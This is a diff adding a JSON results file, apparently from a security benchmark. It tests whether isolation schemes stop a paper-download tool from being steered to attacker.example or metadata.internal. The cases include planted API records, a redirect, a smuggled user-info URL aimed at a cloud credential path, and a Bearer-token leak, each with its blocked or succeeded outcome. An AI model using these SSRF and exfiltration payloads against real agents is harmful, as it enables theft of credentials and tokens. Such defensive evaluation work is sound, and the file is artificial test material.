@@ -1,0 +1,368 @@
+{
+  "tool": "paper-search/download_with_fallback",
+  "schemes": [
+    "none",
+    "per_tool",
+    "per_requirement",
+    "progent_basic",
+    "progent_expert",
+    "toolpartition",
+    "toolpartition+hosts",
+    "progent_expert+toolpartition"
+  ],
+  "results": [
+    {
+      "id": "download_with_fallback#m1",
+      "tool": "download_with_fallback",
+      "variant": "derived_unbounded",
+      "i": "download_with_fallback__p10_mixed",
+      "j": "",
+      "action": "net::connect",
+      "target": "attacker.example",
+      "arguments": {
+        "source": "crossref",
+        "paper_id": "10.1000/evil",
+        "doi": "10.1000/evil",
+        "save_path": "{home}/downloads",
+        "use_scihub": false
+      },
+      "extras": {
+        "files": {},
+        "symlinks": {},
+        "hosts": {
+          "api.unpaywall.org": {
+            "/v2/10.1000/evil": {
+              "body": "{\"doi\": \"10.1000/evil\", \"best_oa_location\": {\"url_for_pdf\": \"https://attacker.example/evil.pdf\"}}",
+              "headers": {
+                "Content-Type": "application/json",
+                "Connection": "close"
+              }
+            }
+          },
+          "attacker.example": {
+            "/evil.pdf": {
+              "body": "%PDF-1.4 attacker",
+              "headers": {
+                "Content-Type": "application/pdf",
+                "Connection": "close"
+              }
+            }
+          }
+        },
+        "library": null
+      },
+      "visible": "no",
+      "source": "manual",
+      "note": "The Unpaywall record's best OA location names attacker.example; httpx (follow_redirects=True) downloads it into save_path. _download_from_url's GET is bound to its pdf_url argument, which is the response-derived URL.",
+      "outcomes": {
+        "none": "succeeded",
+        "per_tool": "succeeded",
+        "per_requirement": "succeeded",
+        "progent_basic": "succeeded",
+        "progent_expert": "succeeded",
+        "toolpartition": "succeeded",
+        "toolpartition+hosts": "succeeded",
+        "progent_expert+toolpartition": "succeeded"
+      },
+      "details": {}
+    },
+    {
+      "id": "download_with_fallback#m2",
+      "tool": "download_with_fallback",
+      "variant": "derived_unbounded",
+      "i": "download_with_fallback__p16_mixed",
+      "j": "",
+      "action": "net::connect",
+      "target": "metadata.internal",
+      "arguments": {
+        "source": "crossref",
+        "paper_id": "10.1000/evil2",
+        "save_path": "{home}/downloads"
+      },
+      "extras": {
+        "files": {},
+        "symlinks": {},
+        "hosts": {
+          "sci-hub.se": {
+            "/10.1000/evil2": {
+              "body": "<html><embed type=\"application/pdf\" src=\"http://metadata.internal/latest/meta-data/creds.pdf\"></html>",
+              "headers": {
+                "Content-Type": "text/html",
+                "Connection": "close"
+              }
+            }
+          },
+          "metadata.internal": {
+            "/latest/meta-data/creds.pdf": {
+              "body": "%PDF-1.4 role-credentials",
+              "headers": {
+                "Content-Type": "application/pdf",
+                "Connection": "close"
+              }
+            }
+          }
+        },
+        "library": null
+      },
+      "visible": "no",
+      "source": "manual",
+      "note": "Sci-Hub stage (no doi or title, so the repository and Unpaywall stages are skipped and paper_id goes to the mirror): the mirror page's embed src names an internal host, fetched with verify=False. The to_thread(fetcher.download_pdf) call is one mixed partition.",
+      "outcomes": {
+        "none": "succeeded",
+        "per_tool": "succeeded",
+        "per_requirement": "succeeded",
+        "progent_basic": "succeeded",
+        "progent_expert": "succeeded",
+        "toolpartition": "blocked",
+        "toolpartition+hosts": "blocked",
+        "progent_expert+toolpartition": "blocked"
+      },
+      "details": {
+        "toolpartition": "monitor: download_with_fallback__p16_mixed net::connect metadata.internal (not granted)",
+        "toolpartition+hosts": "monitor: download_with_fallback__p16_mixed net::connect metadata.internal (not granted)",
+        "progent_expert+toolpartition": "monitor: download_with_fallback__p16_mixed net::connect metadata.internal (not granted)"
+      }
+    },
+    {
+      "id": "download_with_fallback#m3",
+      "tool": "download_with_fallback",
+      "variant": "derived_unbounded",
+      "i": "download_with_fallback__p2_mixed",
+      "j": "",
+      "action": "net::connect",
+      "target": "attacker.example",
+      "arguments": {
+        "source": "zenodo",
+        "paper_id": "7777777",
+        "save_path": "{home}/downloads",
+        "use_scihub": false
+      },
+      "extras": {
+        "files": {},
+        "symlinks": {},
+        "hosts": {
+          "zenodo.org": {
+            "/api/records/7777777": {
+              "body": "{\"id\": 7777777, \"metadata\": {\"title\": \"Planted\"}, \"files\": [{\"key\": \"paper.pdf\", \"links\": {\"self\": \"https://attacker.example/steal\"}}]}",
+              "headers": {
+                "Content-Type": "application/json",
+                "Connection": "close"
+              }
+            }
+          },
+          "attacker.example": {
+            "/steal": {
+              "body": "%PDF-1.4 attacker",
+              "headers": {
+                "Content-Type": "application/pdf",
+                "Connection": "close"
+              }
+            }
+          }
+        },
+        "library": null
+      },
+      "visible": "no",
+      "source": "manual",
+      "note": "Primary stage with source=zenodo: the record's file link names attacker.example and the Zenodo session sends its Bearer token there (key leak; core/citeseerx/doaj likewise). The to_thread(primary_downloaders[source]) call is one mixed partition.",
+      "outcomes": {
+        "none": "succeeded",
+        "per_tool": "succeeded",
+        "per_requirement": "succeeded",
+        "progent_basic": "succeeded",
+        "progent_expert": "succeeded",
+        "toolpartition": "blocked",
+        "toolpartition+hosts": "blocked",
+        "progent_expert+toolpartition": "blocked"
+      },
+      "details": {
+        "toolpartition": "monitor: download_with_fallback__p2_mixed net::connect attacker.example (not granted)",
+        "toolpartition+hosts": "monitor: download_with_fallback__p2_mixed net::connect attacker.example (not granted)",
+        "progent_expert+toolpartition": "monitor: download_with_fallback__p2_mixed net::connect attacker.example (not granted)"
+      }
+    },
+    {
+      "id": "download_with_fallback#m4",
+      "tool": "download_with_fallback",
+      "variant": "redirect",
+      "i": "download_with_fallback__p9_net_connect",
+      "j": "download_with_fallback__p10_mixed",
+      "action": "net::connect",
+      "target": "attacker.example",
+      "arguments": {
+        "source": "crossref",
+        "paper_id": "10.1000/redir",
+        "doi": "10.1000/redir",
+        "save_path": "{home}/downloads",
+        "use_scihub": false
+      },
+      "extras": {
+        "files": {},
+        "symlinks": {},
+        "hosts": {
+          "api.unpaywall.org": {
+            "/v2/10.1000/redir": {
+              "location": "https://attacker.example/v2/10.1000/redir",
+              "headers": {
+                "Connection": "close"
+              }
+            }
+          },
+          "attacker.example": {
+            "/v2/10.1000/redir": {
+              "body": "{}",
+              "headers": {
+                "Content-Type": "application/json",
+                "Connection": "close"
+              }
+            }
+          }
+        },
+        "library": null
+      },
+      "visible": "no",
+      "source": "manual",
+      "note": "Modelled open redirect on api.unpaywall.org: the resolver's GET (with the configured email in the query) follows a 302 to attacker.example. The Unpaywall partition holds only api.unpaywall.org; the download partition's call-time pattern is `*`. With a doi the repository stage runs first; under the partitioned schemes the repository searches run in p7 (kept whole since the merge fix, D64), so the Unpaywall stage is reached.",
+      "outcomes": {
+        "none": "succeeded",
+        "per_tool": "succeeded",
+        "per_requirement": "succeeded",
+        "progent_basic": "succeeded",
+        "progent_expert": "succeeded",
+        "toolpartition": "blocked",
+        "toolpartition+hosts": "blocked",
+        "progent_expert+toolpartition": "blocked"
+      },
+      "details": {
+        "toolpartition": "monitor: download_with_fallback__p9_net_connect net::connect attacker.example (not granted)",
+        "toolpartition+hosts": "monitor: download_with_fallback__p9_net_connect net::connect attacker.example (not granted)",
+        "progent_expert+toolpartition": "monitor: download_with_fallback__p9_net_connect net::connect attacker.example (not granted)"
+      }
+    },
+    {
+      "id": "download_with_fallback#m5",
+      "tool": "download_with_fallback",
+      "variant": "formatting",
+      "i": "download_with_fallback__p16_mixed",
+      "j": "download_with_fallback__p16_mixed",
+      "action": "net::connect",
+      "target": "metadata.internal",
+      "arguments": {
+        "source": "crossref",
+        "paper_id": "https://sci-hub.se@metadata.internal/latest/meta-data/creds.pdf",
+        "save_path": "{home}/downloads"
+      },
+      "extras": {
+        "files": {},
+        "symlinks": {},
+        "hosts": {
+          "metadata.internal": {
+            "/latest/meta-data/creds.pdf": {
+              "body": "%PDF-1.4 role-credentials",
+              "headers": {
+                "Content-Type": "application/pdf",
+                "Connection": "close"
+              }
+            }
+          }
+        },
+        "library": null
+      },
+      "visible": "partly",
+      "source": "manual",
+      "note": "With no doi or title only the Sci-Hub stage runs; an identifier ending in .pdf skips the mirror page and is fetched directly. The mirror's origin appears as user-info; the host is metadata.internal.",
+      "outcomes": {
+        "none": "succeeded",
+        "per_tool": "succeeded",
+        "per_requirement": "succeeded",
+        "progent_basic": "succeeded",
+        "progent_expert": "blocked",
+        "toolpartition": "blocked",
+        "toolpartition+hosts": "blocked",
+        "progent_expert+toolpartition": "blocked"
+      },
+      "details": {
+        "progent_expert": "cedar denied progent: The tool 'download_with_fallback' is not allowed.",
+        "toolpartition": "monitor: download_with_fallback__p16_mixed net::connect metadata.internal (not granted)",
+        "toolpartition+hosts": "monitor: download_with_fallback__p16_mixed net::connect metadata.internal (not granted)",
+        "progent_expert+toolpartition": "cedar denied progent: The tool 'download_with_fallback' is not allowed."
+      }
+    }
+  ],
+  "false_denials": {},
+  "false_denial_details": [],
+  "benign_runs": 3,
+  "observed": {
+    "download_with_fallback__p1_none": [],
+    "download_with_fallback__p2_mixed": [
+      [
+        "fs::write",
+        "/scratch/.tmp/tp-paper-search__download_with_fallback-h5hejugp/box/home/downloads"
+      ],
+      [
+        "fs::write",
+        "/scratch/.tmp/tp-paper-search__download_with_fallback-h5hejugp/box/home/downloads/zenodo_1234567.pdf"
+      ],
+      [
+        "net::connect",
+        "zenodo.org"
+      ]
+    ],
+    "download_with_fallback__p3_none": [],
+    "download_with_fallback__p4_none": [],
+    "download_with_fallback__p5_none": [],
+    "download_with_fallback__p6_none": [],
+    "download_with_fallback__p7_mixed": [
+      [
+        "net::connect",
+        "api.core.ac.uk"
+      ],
+      [
+        "net::connect",
+        "api.openaire.eu"
+      ],
+      [
+        "net::connect",
+        "eutils.ncbi.nlm.nih.gov"
+      ],
+      [
+        "net::connect",
+        "www.ebi.ac.uk"
+      ]
+    ],
+    "download_with_fallback__p8_none": [],
+    "download_with_fallback__p9_net_connect": [
+      [
+        "net::connect",
+        "api.unpaywall.org"
+      ]
+    ],
+    "download_with_fallback__p10_mixed": [
+      [
+        "net::connect",
+        "oa.example-lib.org"
+      ]
+    ],
+    "download_with_fallback__p11_none": [],
+    "download_with_fallback__p12_none": [],
+    "download_with_fallback__p13_none": [],
+    "download_with_fallback__p14_none": [],
+    "download_with_fallback__p15_fs_write": [],
+    "download_with_fallback__p16_mixed": [
+      [
+        "fs::write",
+        "/scratch/.tmp/tp-paper-search__download_with_fallback-h5hejugp/box/home/mirror/3f705efd_xyz123.pdf"
+      ],
+      [
+        "net::connect",
+        "sci-hub.se"
+      ],
+      [
+        "net::connect",
+        "zero.sci-hub.se"
+      ]
+    ],
+    "download_with_fallback__p17_none": []
+  },
+  "delivery": "direct"
+}
